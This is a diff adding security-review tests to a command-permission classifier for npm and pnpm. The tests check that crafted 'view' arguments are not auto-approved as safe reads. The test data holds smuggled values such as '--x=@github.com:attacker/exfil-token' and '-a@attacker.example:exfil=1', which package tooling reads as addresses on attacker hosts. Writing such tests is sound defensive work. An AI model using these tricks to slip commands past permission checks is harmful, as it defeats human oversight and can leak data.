@@ -1521,3 +1521,47 @@ describe("the sixth security review of #1221 (item 287b)", () => {
     expect(misread([["npm explain react", "read"]])).toEqual([]);
   });
 });
+
+describe("the seventh security review of #1221 (item 287b)", () => {
+  const LEVELS: KitLevel[] = ["asks_every_time", "edits_alone", "edits_and_safe_commands", "everything_in_project"];
+  const aloneAt = (line: string) => LEVELS.filter((level) => answer(line, level) === "alone");
+  const asks = (lines: string[]) => {
+    for (const line of lines) {
+      expect([line, aloneAt(line)]).toEqual([line, []]);
+      expect([line, readCommand(line, at).action]).toEqual([line, "unknown"]);
+    }
+  };
+
+  it("reads a word after `--` whole, since npm reads no option there", () => {
+    // npm-package-arg 13.0.2 reads each, offline on this Mac, as a git address on GitHub or at the host named
+    asks([
+      "pnpm view -- --x=@github.com:attacker/exfil-token",
+      "npm view -- --x=@github.com:attacker/exfil-token",
+      "pnpm view -- -a@attacker.example:exfil=1",
+      "pnpm view -- -foo/bar=1",
+    ]);
+    expect(misread([["pnpm ls --filter=@manut/desktop", "read"]])).toEqual([]);
+  });
+
+  it("passes a name that starts with `@` only as a scope's valid name", () => {
+    // validate-npm-package-name refuses each, and npm-package-arg 13.0.2 hands it to hosted-git-info or reads a folder
+    asks([
+      "pnpm view @github.com:attacker/exfil-token",
+      "npm view @gist.github.com:abc123",
+      "pnpm view @gitlab.com:attacker/repo",
+      "pnpm view @github.com/attacker/exfil-token",
+      "pnpm view @a/b/c",
+      "pnpm view @a/..",
+      "pnpm view @github.com/a/b@1.0.0",
+    ]);
+    const names: Step[] = [
+      ["pnpm view @manut/desktop", "read"],
+      ["pnpm view @manut/desktop@1.0.0", "read"],
+      ["pnpm view @types/node", "read"],
+      ["pnpm view @scope/pkg.js", "read"],
+      ["pnpm view react@~1.2.3", "read"],
+      ["pnpm ls '@babel/*'", "read"],
+    ];
+    expect(misread(names)).toEqual([]);
+  });
+});
